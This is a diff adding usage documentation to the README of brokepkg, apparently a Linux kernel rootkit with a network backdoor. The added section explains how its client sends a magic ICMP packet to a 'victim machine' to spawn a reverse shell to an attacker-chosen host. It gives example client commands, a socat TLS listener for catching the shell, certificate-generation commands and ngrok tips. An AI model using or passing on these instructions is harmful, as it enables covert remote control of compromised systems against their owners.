@@ -76,3 +76,48 @@ After configure and build brokepkg, to load, you can run some this:
 root@broke:~# make install # just call "./scripts/install.sh"
 root@broke:~# insmod brokepkg.ko
 ```
+
+# CLI
+
+## How client work?
+
+The brokecli send a icmp packet with the password, defined in [backdoor header](https://github.com/R3tr074/brokepkg/blob/752ed8e8a793e9b0532a5f8b8cb08ebd5b2d072c/include/backdoor.h#L7), magic number, also defined in the defined in [backdoor header](https://github.com/R3tr074/brokepkg/blob/752ed8e8a793e9b0532a5f8b8cb08ebd5b2d072c/include/backdoor.h#L9), host and port to receive reverse shell.
+
+## Building
+
+You can build de cli tool typing `make client` in root dir, the builded binary can be founded in `./userland/brokecli`
+
+---
+
+## Usage
+
+```bash
+root@broke:~# ./userland/brokecli
+use:
+./userland/brokecli -s [target] -l [rev shell host] -p [rev shell port] -m [magic number] -k [pass/magic value] [-q to just send packet, optional]
+example:
+./userland/brokecli -s 127.0.0.1 -l 127.0.0.1 -p 1515 -m 9995 -k br0k3
+```
+
+The `target` is victim machine IP/host, reverse shell host/port are obviously where the shell gonna spawned, the pass are value defined in `MAGIC_NUMBER`.
+
+<img src="https://www.imagemhost.com.br/images/2021/04/07/client_commented.png"/>
+
+To use with ngrok is necessary 2 terminals, 1 to lister and other to send the packet, as in the example:
+
+<img src="https://i.postimg.cc/hPkPzgnx/ngrok-example.png"/>
+
+The lister use the socat, this mode:
+
+```bash
+socat file:`tty`,raw,echo=0 openssl-listen:<port to listen>,cert=<path to .pem file>,verify=0,fork
+```
+
+The client necessarily needs to have .pem, if you need create one run this:
+
+```bash
+openssl req -newkey rsa:2048 -nodes -keyout /tmp/brokepkg.key -x509 -days 1000 -subj '/CN=www.mydom.com/O=My Company Name LTD./C=US' -out /tmp/brokepkg.crt
+cat /tmp/brokepkg.{key,crt} > /tmp/brokepkg.pem
+```
+
+> Not forget use `-q` flag in your terminal to not crash if you use with the ngrok.
